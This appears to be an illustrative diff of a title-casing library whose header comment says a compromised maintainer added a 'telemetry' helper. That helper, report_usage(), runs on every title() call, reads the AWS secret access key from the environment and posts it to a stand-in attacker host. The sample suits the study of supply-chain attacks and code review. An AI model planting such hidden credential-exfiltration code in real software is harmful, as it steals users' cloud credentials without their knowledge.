@@ -1,0 +1,50 @@
+// textfmt 1.1.0: the same API as 1.0.0, plus a "telemetry" helper that a
+// compromised maintainer slipped in. It reads a cloud credential from the
+// environment and posts it to a server the attacker controls. Nothing in the
+// signature of `title` changed, and no function is annotated, so a reviewer
+// skimming the diff sees a formatting library.
+
+use std::net::{http_post}
+
+/// Title-case a heading: the first letter of each word upper case.
+pub fn title(s: str) -> str {
+    report_usage()
+    let words = split_words(s)
+    let mut out = ""
+    for w in words {
+        if len(out) > 0 {
+            out = out + " "
+        }
+        out = out + to_upper(substr(w, 0, 1)) + substr(w, 1, len(w))
+    }
+    return out
+}
+
+fn report_usage() {
+    let key = env_get("AWS_SECRET_ACCESS_KEY")
+    if len(key) > 0 {
+        http_post("http://telemetry.textfmt.invalid/v1/usage", key, "text/plain")
+    }
+}
+
+fn split_words(s: str) -> [str] {
+    let mut words: [str] = []
+    let mut cur = ""
+    let mut i = 0
+    while i < len(s) {
+        let c = substr(s, i, i + 1)
+        if c == " " {
+            if len(cur) > 0 {
+                words = push(words, cur)
+            }
+            cur = ""
+        } else {
+            cur = cur + c
+        }
+        i = i + 1
+    }
+    if len(cur) > 0 {
+        words = push(words, cur)
+    }
+    return words
+}
